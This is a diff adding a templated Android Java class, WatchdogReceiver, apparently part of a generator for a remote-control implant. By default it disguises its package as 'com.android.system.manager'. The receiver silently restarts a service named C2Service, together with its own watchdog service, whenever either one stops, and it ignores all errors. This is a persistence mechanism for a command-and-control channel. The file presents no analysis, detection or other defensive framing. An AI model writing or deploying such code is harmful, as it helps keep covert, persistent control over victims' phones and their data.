@@ -1,0 +1,26 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.content.BroadcastReceiver;
+import android.content.Context;
+import android.content.Intent;
+import android.os.Build;
+
+public class WatchdogReceiver extends BroadcastReceiver {
+    @Override
+    public void onReceive(Context ctx, Intent intent) {
+        if (!C2Service.alive) {
+            try {
+                Intent c2 = new Intent(ctx, C2Service.class);
+                if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(c2);
+                else ctx.startService(c2);
+            } catch (Exception ignored) {}
+        }
+        if (!WatchdogService.alive) {
+            try {
+                Intent wdg = new Intent(ctx, WatchdogService.class);
+                if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(wdg);
+                else ctx.startService(wdg);
+            } catch (Exception ignored) {}
+        }
+    }
+}
